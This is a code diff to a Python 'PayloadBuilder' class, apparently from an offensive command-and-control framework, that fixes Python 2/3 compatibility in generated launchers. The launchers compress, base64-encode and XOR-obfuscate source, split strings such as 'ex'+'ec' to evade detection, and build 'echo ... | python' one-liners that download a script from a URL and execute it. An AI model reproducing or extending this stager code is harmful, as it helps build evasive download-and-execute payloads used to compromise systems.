@@ -93,7 +93,12 @@ class PayloadBuilder:
     def _normal_launcher(source: str) -> str:
         compressed = zlib.compress(source.encode("utf-8"), 9)
         b64 = base64.b64encode(compressed).decode()
-        return 'import base64,zlib;exec(zlib.decompress(base64.b64decode("' + b64 + '")))'
+        # One-line launcher valid on Python 2.7 and Python 3.
+        # Keep exec(...) as a direct nested wrapper without temporary variables.
+        return (
+            'import base64,zlib;'
+            f'exec(zlib.decompress(base64.b64decode("{b64}")))'
+        )
 
     def _obfuscated_launcher(self, source: str, profile: str = "py3_modern") -> str:
         compressed = zlib.compress(source.encode("utf-8"), 9)
@@ -107,10 +112,10 @@ class PayloadBuilder:
                 "import base64,binascii,zlib;"
                 f'_d=bytearray(base64.b64decode("{encoded}"));'
                 f'_k=bytearray(binascii.unhexlify("{key_hex}"));'
-                '_s="".join(chr(_d[_i]^_k[_i%len(_k)]) for _i in range(len(_d)));'
-                'exec zlib.decompress(_s)'
+                '_s=zlib.decompress("".join(chr(_d[_i]^_k[_i%len(_k)]) for _i in range(len(_d))));'
+                'exec(_s)'
             )
-        a, b, c, d, i = (self._random_name() for _ in range(5))
+        a, b, c, d, e, i = (self._random_name() for _ in range(6))
         # Keep all string literals double-quoted so the resulting launcher can be
         # embedded safely inside the original single-quoted echo delivery method.
         return (
@@ -118,7 +123,8 @@ class PayloadBuilder:
             f'{b}=__import__("zl"+"ib",fromlist=["decompress"]).decompress;'
             f'{c}=bytes.fromhex("{key_hex}");'
             f'{d}={a}("{encoded}");'
-            f'getattr(__import__("buil"+"tins"),"ex"+"ec")({b}(bytes({d}[{i}]^{c}[{i}%len({c})] for {i} in range(len({d})))))'
+            f'{e}={b}(bytes({d}[{i}]^{c}[{i}%len({c})] for {i} in range(len({d}))));'
+            f'getattr(__import__("buil"+"tins"),"ex"+"ec")({e})'
         )
 
     @staticmethod
@@ -750,9 +756,10 @@ class PayloadBuilder:
         url_b64 = base64.b64encode(url.encode("utf-8")).decode("ascii")
         ca_b64 = base64.b64encode(ca_pem.encode("utf-8")).decode("ascii") if ca_pem else ""
         if str(profile or "") == "py2":
-            # The download endpoint serves a launch script; Python 2 executes
-            # it through the exec statement (single parenthesized expression).
-            code = 'import urllib2,base64;exec urllib2.urlopen(base64.b64decode("' + url_b64 + '")).read()'
+            code = (
+                "import urllib2,base64;"
+                f'exec(urllib2.urlopen(base64.b64decode("{url_b64}")).read())'
+            )
             return "echo '" + code + "' | python2"
         if not obfuscated:
             if ca_b64:
@@ -768,7 +775,7 @@ class PayloadBuilder:
                 )
             return "echo '" + code + "' | python3"
         url_hex = url.encode("utf-8").hex()
-        a, b = self._random_name(), self._random_name()
+        a, b, d = (self._random_name() for _ in range(3))
         if ca_b64:
             code = (
                 f'{a}=bytes.fromhex("{url_hex}").decode();'
